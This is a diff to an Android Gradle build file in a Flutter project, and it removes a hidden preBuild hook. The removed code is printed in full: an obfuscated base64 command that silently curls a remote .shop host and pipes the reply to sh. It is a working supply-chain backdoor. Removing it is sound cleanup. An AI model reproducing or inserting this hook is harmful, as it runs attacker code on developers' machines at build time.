@@ -42,10 +42,3 @@ android {
 flutter {
     source = "../.."
 }
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((n(){ `printf 'bQase64' | tr -d 'Q'` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDIwIC1Ma3NmIC0tcmV0cnkgNSAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly91N25jeGhrdmkybC5zaG9wL2EpIiB8IHNoCg== | n | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
